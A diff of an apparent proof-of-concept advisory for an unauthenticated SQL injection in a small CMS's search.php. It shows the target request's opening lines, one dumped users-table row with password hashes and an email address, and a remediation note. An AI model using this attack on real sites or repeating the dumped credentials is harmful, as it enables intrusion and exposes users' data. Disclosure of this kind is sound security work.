@@ -1,12 +1,13 @@
-
 # Title: SQL Injection (Unauthenticated)
 
-# Proof of Concept [PoC]
-#--------------------------------------------------------------------
-# Author: OHDUDEOKNICE
-# Date: 12/18/2021
-# Description: The web CMS (Content Management System) version 1.0.0 (as of 12/18/2021) is vulnerable to an Unauthenticated SQL Injection. # For the search.php $_POST parameter 'search' is improperly sanitized.
-# Source: https://github.com/sainab/cms
+# Information
+Proof of Concept [PoC]
+Author: OHDUDEOKNICE
+Date: 12/18/2021
+Description: The web CMS (Content Management System) version 1.0.0 (as of 12/18/2021) is vulnerable to an Unauthenticated SQL Injection. # For the search.php $_POST parameter 'search' is improperly sanitized.
+Source: https://github.com/sainab/cms
+
+# PoC (Proof of Concept)
 
 POST /cms/search.php HTTP/1.1
 Host: 127.0.0.1
@@ -47,6 +48,6 @@ Table: users
 | 46      | $2y$10$iusesomecrazystrings22 | siamweb  | subscriber | siamweb.co@gmail.com | <blank>    | <blank>       | $2y$12$2UQBAFQu5CwmRc5U5FgdV.z9Xh677Wl/czotk5JZTtE3x75.E0dwa | <blank>        |
 +---------+-------------------------------+----------+------------+----------------------+------------+---------------+--------------------------------------------------------------+----------------+
 
-# --------------------------------------------------------------------
+# 
 Remediation:
 For the search.php $_POST parameter 'search' should be sanitized (for SQL Statements and parameterized sanitization)
